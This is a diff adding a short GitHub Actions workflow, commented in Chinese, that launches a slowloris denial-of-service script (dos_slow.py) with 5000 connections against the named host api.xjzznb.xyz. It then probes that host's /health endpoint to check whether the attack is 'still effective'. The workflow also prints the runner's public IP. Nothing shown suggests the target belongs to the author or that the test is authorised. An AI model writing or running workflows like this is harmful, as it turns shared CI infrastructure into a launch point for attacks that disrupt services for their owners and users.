@@ -1,0 +1,21 @@
+name: diagslow
+
+# 单 runner 诊断 slowloris 是否仍有效 (5000 连接 35 秒 + /health 每 3 秒探针)
+on:
+  workflow_dispatch:
+
+jobs:
+  slow:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: slowloris diag
+        run: |
+          echo "== ip =="; curl -s -m 8 https://ifconfig.me || true; echo
+          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns 5000 --duration 35 --drip 8
+          echo "== after =="
+          for i in 1 2 3; do curl -s -m 8 -o /dev/null -w "health %{http_code} %{time_total}s\n" https://api.xjzznb.xyz/health; done
